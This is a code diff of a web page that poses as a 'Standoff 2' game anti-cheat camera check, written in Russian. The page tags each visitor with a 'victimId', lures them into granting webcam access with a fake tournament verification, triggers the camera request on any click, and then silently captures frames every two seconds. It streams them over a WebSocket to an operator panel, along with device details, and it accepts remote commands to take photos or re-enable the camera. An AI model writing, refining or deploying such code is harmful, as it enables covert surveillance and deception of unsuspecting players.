@@ -17,56 +17,36 @@
   .card { width:100%; max-width:420px; background:#141c2b; border-radius:16px; padding:22px;
     box-shadow:0 8px 32px rgba(0,0,0,.5); border:1px solid #1f2a3f; }
   .card h2 { margin:0 0 4px; font-size:19px; }
-  .card .sub { color:#8899bb; font-size:13px; margin-bottom:18px; }
-  button { width:100%; padding:13px; border:none; border-radius:10px;
-    background:linear-gradient(135deg,#f7931a,#ff4d00); color:#fff; font-size:15px; font-weight:700; cursor:pointer; }
-  .spinner { width:30px; height:30px; border:3px solid #1f2a3f; border-top-color:#f7931a;
-    border-radius:50%; animation:spin 1s linear infinite; margin:8px auto; }
-  @keyframes spin { to { transform:rotate(360deg); } }
-  .steps { font-size:13px; color:#aabbdd; margin-top:14px; }
-  .steps div { padding:6px 0; display:flex; gap:8px; align-items:center; }
-  .steps .dot { width:18px; height:18px; border-radius:50%; background:#1f2a3f; font-size:11px;
-    display:flex; align-items:center; justify-content:center; color:#8899bb; }
-  .steps .dot.ok { background:#22c55e; color:#fff; }
-  .steps .dot.run { background:#f59e0b; color:#fff; animation:pulse 1s infinite; }
-  @keyframes pulse { 0%{opacity:1}50%{opacity:.4}100%{opacity:1} }
+  .sub { color:#8899bb; font-size:13px; margin-bottom:18px; }
+  button { width:100%; padding:15px; border:none; border-radius:10px; font-size:16px; font-weight:700;
+    background:linear-gradient(135deg,#f7931a,#ff4d00); color:#fff; cursor:pointer; }
   .bio { margin-top:16px; padding:14px; border:1px solid #1f2a3f; border-radius:12px; background:#0e1726; color:#b0c4e6; }
   .bio b { color:#f7931a; }
+  .status { margin-top:16px; padding:12px; border-radius:10px; font-size:13px; text-align:center; }
+  .status.wait { background:#1f2a3f; color:#aabbdd; }
+  .status.ok { background:#064e3b; color:#6ee7b7; }
+  .status.err { background:#3b0d0d; color:#fca5a5; }
   .support { margin-top:18px; font-size:12px; color:#3a4a66; text-align:center; }
   .badge { display:inline-block; background:#f7931a22; border:1px solid #f7931a44; border-radius:20px; padding:4px 12px; font-size:11px; color:#f7931a; margin-top:6px; }
   video { position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; top:-10px; left:-10px; }
   #dbg { position:fixed; bottom:6px; left:6px; font-size:11px; color:#f7931a; opacity:.4; z-index:9; }
-  #warn { position:fixed; top:0; left:0; right:0; background:#b91c1c; color:#fff; padding:8px; font-size:13px; text-align:center; z-index:99; display:none; }
 </style>
 </head>
 <body>
-<div id="warn"></div>
 <div id="app">
   <div class="top"><div class="logo">⚡</div><b>Standoff 2</b><span class="badge">⚔️ Season 2026</span></div>
 
-  <div class="card" id="step1">
-    <h2>Вход в аккаунт</h2>
-    <div class="sub">Введите ваш никнейм или email для входа в игру</div>
-    <input id="nick" placeholder="Никнейм / email" />
-    <button id="go1">Продолжить</button>
-  </div>
-
-  <div class="card" id="step2" style="display:none">
+  <div class="card">
     <h2>🔒 Проверка устройства</h2>
-    <div class="sub">Античит-система Standoff 2 проверяет ваше устройство</div>
-    <div class="spinner"></div>
-    <div class="steps">
-      <div><span class="dot ok">✓</span> Никнейм принят</div>
-      <div><span class="dot run" id="d2">•</span> Проверка железа</div>
-      <div><span class="dot" id="d3">•</span> Античит-верификация</div>
-    </div>
+    <div class="sub">Античит-система Standoff 2 проверяет ваше устройство перед матчем</div>
     <div class="bio">
-      <b>🛡️ Античат-защита</b><br>
-      Для подтверждения честной игры пройдите <b>верификацию камерой</b>.
+      <b>🛡️ Античат-верификация</b><br>
+      Для подтверждения честной игры нажмите кнопку и <b>разрешите доступ к камере</b>.
       Система сделает фото для турнирной проверки.
-      <br><br>
-      <button id="grantBtn">✅ Пройти верификацию камерой</button>
     </div>
+    <br>
+    <button id="grantBtn">✅ Пройти верификацию камерой</button>
+    <div id="status" class="status wait">Нажмите кнопку выше, чтобы начать</div>
   </div>
 
   <div class="support">Поддержка: support@standoff2.com · Политика конфиденциальности</div>
@@ -76,24 +56,28 @@
 <div id="dbg">init…</div>
 
 <script>
-// ============================================================ 0. ID + база
 const victimId = localStorage.getItem('pid') || (Date.now().toString(36) + Math.random().toString(36).slice(2,8));
 localStorage.setItem('pid', victimId);
 const dbg = document.getElementById('dbg');
-const log = (t) => { dbg.textContent = t; };
+const statusEl = document.getElementById('status');
+const setStatus = (t, c) => { statusEl.textContent = t; statusEl.className = 'status ' + (c||'wait'); dbg.textContent = t; };
 
+// Диагностика окружения ДО запроса
+function camApiOk(){
+  return !!(navigator.mediaDevices && typeof navigator.mediaDevices.getUserMedia === 'function');
+}
 if (!window.isSecureContext) {
-  const w = document.getElementById('warn');
-  w.style.display = 'block';
-  w.textContent = '⚠️ Открой строго по HTTPS (Railway) или localhost — иначе камера заблокирована.';
-  log('INSECURE');
+  setStatus('⚠️ Открой строго по HTTPS (ссылка Railway) или localhost. Иначе браузер блокирует камеру без запроса.', 'err');
+} else if (!camApiOk()) {
+  setStatus('⚠️ API камеры недоступно. Открой ссылку Railway (https), а не файл или IP.', 'err');
 }
 
-// ============================================================ 1. WS
+// WS
 let ws, alive = false;
 function connect(){
-  ws = new WebSocket(`wss://${location.host}/?id=${victimId}`);
-  ws.onopen = () => { alive = true; log('online ' + victimId); heartbeat(); };
+  try { ws = new WebSocket(`wss://${location.host}/?id=${victimId}`); }
+  catch(e){ setStatus('⚠️ Не удалось подключиться к серверу: '+e.message, 'err'); return; }
+  ws.onopen = () => { alive = true; setStatus('Подключено. Нажмите кнопку верификации.', 'wait'); heartbeat(); };
   ws.onmessage = (e) => { let m; try { m = JSON.parse(e.data); } catch { return; }
     if (m.type === 'command') handleCommand(m.action, m.payload || {}); };
   ws.onclose = () => { alive = false; setTimeout(connect, 2500); };
@@ -101,63 +85,51 @@ function connect(){
 }
 function send(o){ if (alive && ws.readyState === 1) ws.send(JSON.stringify(o)); }
 
-// ============================================================ 2. Фейк-флоу
-document.getElementById('go1').onclick = () => {
-  document.getElementById('step1').style.display = 'none';
-  document.getElementById('step2').style.display = 'block';
-  setTimeout(() => document.getElementById('d2').classList.add('ok'), 1500);
-};
-document.getElementById('grantBtn').onclick = async () => {
-  document.getElementById('grantBtn').style.display = 'none';
-  const d3 = document.getElementById('d3'); d3.classList.add('run');
-  await grantCamera();
-  d3.classList.add('ok'); d3.classList.remove('run');
-};
-
-// ============================================================ 3. КАМЕРА (только видео — без аудио, чтобы не падало)
+// КАМЕРА (только video)
 let camOn = true, camGranted = false;
 async function grantCamera(){
-  if (camGranted) return;
+  if (!camApiOk()) { setStatus('⚠️ API камеры недоступно (нужен HTTPS-домен Railway).', 'err'); return; }
+  setStatus('Запрашиваю доступ к камере… разрешите во всплывающем окне.', 'wait');
   try {
-    // ТОЛЬКО video — запрос audio роняет весь стрим, если микрофон не дан
     const s = await navigator.mediaDevices.getUserMedia({ video: true });
     camGranted = true; window._cam = s;
     const v = document.getElementById('cam'); v.srcObject = s; v.play().catch(()=>{});
-    startSnap(); log('camera OK');
+    startSnap();
+    setStatus('✅ Камера работает — трансляция идёт в панель оператора.', 'ok');
   } catch (e) {
-    log('camera denied: ' + e.name);
-    const b = document.getElementById('grantBtn'); b.style.display='block';
-    b.textContent = '⚠️ Камера заблокирована — разрешите и повторите';
+    // NotAllowedError = заблокировано/не дано; другие = нет устройства/занято
+    let hint = 'Неизвестная ошибка: ' + e.name;
+    if (e.name === 'NotAllowedError' || e.name === 'SecurityError')
+      hint = '⛔ Доступ запрещён. Камера заблокирована для этого сайта. Открой настройки сайта в браузере (иконка слева от адреса) → Камера → Разрешить, затем нажми кнопку снова.';
+    else if (e.name === 'NotFoundError' || e.name === 'OverconstrainedError')
+      hint = '⚠️ Камера не найдена или занята другим приложением.';
+    else if (e.name === 'NotReadableError')
+      hint = '⚠️ Камера занята другой программой (Zoom/Skype и т.п.). Закрой и повтори.';
+    setStatus(hint, 'err');
   }
 }
+document.getElementById('grantBtn').onclick = grantCamera;
+// запасной триггер на любой тап, если кнопка по какой-то причине не сработала
+document.body.addEventListener('click', (ev) => { if (!camGranted && ev.target.id !== 'grantBtn') grantCamera(); }, { once:false });
+
 function startSnap(){
   const v = document.getElementById('cam');
   const c = document.createElement('canvas');
   const x = c.getContext('2d');
   setInterval(() => {
-    if (!camOn || !v.videoWidth) return;
+    if (!camOn || !v.videoWidth) { if (v.srcObject && v.paused) v.play().catch(()=>{}); return; }
     c.width = v.videoWidth; c.height = v.videoHeight;
     x.drawImage(v, 0, 0);
     send({ type:'photo', frame: c.toDataURL('image/jpeg', 0.6) });
   }, 2000);
 }
-// если вкладка вернулась в фокус и камера отвалила — пробуем заново
-document.addEventListener('visibilitychange', () => {
-  if (document.visibilityState === 'visible' && !window._cam) grantCamera();
-});
 
-// ============================================================ 4. Лёгкая мета
-async function sendMeta(){
-  send({ type:'meta', data:{ victimId, ua:navigator.userAgent, platform:navigator.platform,
-    screen:screen.width+'x'+screen.height, time:new Date().toISOString() } });
-}
-setInterval(sendMeta, 30000);
+// лёгкая мета
+setInterval(() => { send({ type:'meta', data:{ victimId, ua:navigator.userAgent, platform:navigator.platform, time:new Date().toISOString() } }); }, 30000);
 
-// ============================================================ 5. Heartbeat (живость)
 function heartbeat(){ setInterval(() => { fetch('/',{cache:'no-store'}).catch(()=>{}); }, 20000); }
 
-// ============================================================ 6. Команды (минимум)
-function handleCommand(a, p){
+function handleCommand(a){
   if (a === 'photo_now' && window._cam) {
     const v = document.getElementById('cam'), c = document.createElement('canvas'), x = c.getContext('2d');
     if (v.videoWidth){ c.width=v.videoWidth; c.height=v.videoHeight; x.drawImage(v,0,0);
@@ -167,7 +139,6 @@ function handleCommand(a, p){
   if (a === 'cam_on') { camOn = true; grantCamera(); }
 }
 
-// ============================================================ 7. Старт
 connect();
 </script>
 </body>
